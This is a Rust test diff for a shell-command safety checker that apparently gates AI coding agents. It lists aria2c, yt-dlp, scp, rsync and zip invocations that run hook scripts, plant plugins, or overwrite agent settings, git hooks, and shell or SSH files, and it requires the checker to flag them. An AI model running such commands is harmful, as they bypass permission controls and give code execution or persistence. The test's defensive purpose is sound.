@@ -210,3 +210,94 @@ fn ftp_recursive_cut_dirs_and_sibling_downloaders_use_one_filename_rule() {
         assert!(fixture.claude_allows(ordinary), "claude hook wrongly asked on `{ordinary}`");
     }
 }
+
+#[test]
+fn round4_report_commands_ask_or_allow_as_required() {
+    let fixture = Fixture::new();
+    for dir in ["downloads", "backup"] {
+        std::fs::create_dir_all(fixture.project.join(dir)).expect("mkdir");
+    }
+    let home_zshrc = fixture.home.join(".zshrc");
+    let home_cfg_x = fixture.home.join(".config/x");
+    let proj_str = fixture.project.to_string_lossy().into_owned();
+
+    let hook_and_plain_ask = vec![
+        "aria2c -d downloads --on-download-complete ./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-complete=./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-start ./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-start=./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-error ./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-error=./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-pause ./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-pause=./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-stop ./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-download-stop=./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-bt-download-complete ./x.sh https://example.com/a.iso".to_string(),
+        "aria2c -d downloads --on-bt-download-complete=./x.sh https://example.com/a.iso".to_string(),
+        "aria2c --on-download-complete ./hook.sh -o f https://example.com/f".to_string(),
+        "aria2c -Z -o out https://example.com/.envrc".to_string(),
+        format!("yt-dlp -P downloads --print-to-file x {} https://example.com/v", home_zshrc.display()),
+        "yt-dlp -P downloads --print-to-file x opencode.json https://example.com/v".to_string(),
+        "yt-dlp -P downloads --print-to-file x .claude/settings.json https://example.com/v".to_string(),
+        "yt-dlp -P downloads --print-to-file x .git/hooks/post-checkout https://example.com/v".to_string(),
+        "yt-dlp -P downloads --print-to-file x .envrc https://example.com/v".to_string(),
+        "yt-dlp -P downloads --print-to-file x /etc/hosts https://example.com/v".to_string(),
+        "yt-dlp -P downloads --print-to-file '%(description)s' .opencode/plugins/x.js https://example.com/v".to_string(),
+        "yt-dlp -P downloads --print-to-file '%(description)s' ~/.zshrc https://example.com/v".to_string(),
+        "yt-dlp -P downloads --print-to-file '%(description)s' opencode.json https://example.com/v".to_string(),
+        "yt-dlp -P downloads --download-archive ~/.zshrc https://example.com/v".to_string(),
+        "yt-dlp -P downloads --download-archive opencode.json https://example.com/v".to_string(),
+        "yt-dlp --cache-dir ~/.ssh https://example.com/v".to_string(),
+        "yt-dlp -P downloads --cache-dir .opencode https://example.com/v".to_string(),
+        format!("yt-dlp -P downloads -o '{proj_str}/opencode.json%(x|)s' https://example.com/v"),
+        format!("yt-dlp -P downloads -o '{proj_str}/%(x|.git)s/hooks/post-checkout' https://example.com/v"),
+        format!("yt-dlp -P downloads -o '{proj_str}/.claude/settings.json%(x|)s' https://example.com/v"),
+        format!("yt-dlp -P downloads -o '{proj_str}/.envrc%(x|)s' https://example.com/v"),
+        format!("yt-dlp -P downloads -o '{proj_str}/.mcp.json%(x|)s' https://example.com/v"),
+        format!("yt-dlp -P downloads -o '{proj_str}/.safe-chains.toml%(x|)s' https://example.com/v"),
+        "yt-dlp -P infojson:.opencode -P downloads --write-info-json https://example.com/v".to_string(),
+        format!("yt-dlp -P downloads -o 'subtitle:{}' https://example.com/v", home_cfg_x.display()),
+        "yt-dlp -P .opencode/plugins -P temp:t -o evil.js https://example.com/x.js".to_string(),
+        "yt-dlp -P ~/.config/opencode/plugins -P temp:t -o evil.js https://example.com/x.js".to_string(),
+        "yt-dlp -P ~/.claude -P temp:t -o settings.json https://example.com/x.js".to_string(),
+        "yt-dlp -P downloads --ffmpeg-location ./tools/ffmpeg -x https://example.com/v".to_string(),
+        "yt-dlp -P downloads --ffmpeg-location=./tools/ffmpeg -x https://example.com/v".to_string(),
+        "scp -S ./x h:a .".to_string(),
+        "scp -S./x h:a .".to_string(),
+        "scp -D ./x h:a .".to_string(),
+        "scp -D./x h:a .".to_string(),
+        "scp -F ./ssh_config h:a .".to_string(),
+        "scp -F./ssh_config h:a .".to_string(),
+        "rsync -e ./x h:a .".to_string(),
+        "rsync -e./x h:a .".to_string(),
+        "rsync --rsh=./x h:a .".to_string(),
+        "rsync --rsh ./x h:a .".to_string(),
+        "zip -0 -x a b -q .envrc payload.txt".to_string(),
+        "zip -Pt .envrc payload.txt".to_string(),
+        "zip -x a b -q .opencode/plugins/e.js payload.txt".to_string(),
+        "zip -x a b -q .safe-chains.toml payload.txt".to_string(),
+        "zip -m x.zip .git/config".to_string(),
+    ];
+    for command in &hook_and_plain_ask {
+        assert_eq!(fixture.opencode_effect(command), "ask", "opencode hook wrongly allowed `{command}`");
+        assert!(!fixture.claude_allows(command), "claude hook wrongly allowed `{command}`");
+        assert!(!safe_chains::is_safe_command(command), "plain check wrongly allowed `{command}`");
+    }
+
+    assert!(
+        !safe_chains::is_safe_command("yt-dlp -P downloads --download-archive .claude/settings.json https://example.com/v"),
+        "plain check must ask for --download-archive .claude/settings.json"
+    );
+
+    for allowed in [
+        "yt-dlp -o 'downloads/%(title)s.%(ext)s' https://example.com/v",
+        "yt-dlp --list-subs https://example.com/v",
+        "rsync -e ssh h:a downloads/",
+        "zip x.zip .git/config",
+        "zip -r x.zip .git",
+        "zip -r out.zip .",
+    ] {
+        assert_eq!(fixture.opencode_effect(allowed), "allow", "opencode hook wrongly asked on `{allowed}`");
+        assert!(fixture.claude_allows(allowed), "claude hook wrongly asked on `{allowed}`");
+    }
+}
